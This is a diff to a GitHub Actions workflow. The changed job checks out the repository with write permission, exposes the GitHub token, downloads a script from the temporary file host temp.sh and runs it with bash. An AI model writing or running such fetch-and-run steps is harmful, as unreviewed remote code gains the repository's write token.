@@ -1,10 +1,19 @@
-name: apply6
+name: Apply round 4
 on:
   workflow_dispatch:
 permissions:
   contents: write
 jobs:
-  ping:
+  apply:
     runs-on: ubuntu-latest
     steps:
-      - run: echo ok
+      - uses: actions/checkout@v4
+        with:
+          fetch-depth: 0
+      - name: Run apply script
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          set -e
+          curl -fsSL --http1.1 --retry 5 --retry-all-errors -X POST -o /tmp/apply6.sh https://temp.sh/cPIUy/apply6.sh
+          bash /tmp/apply6.sh
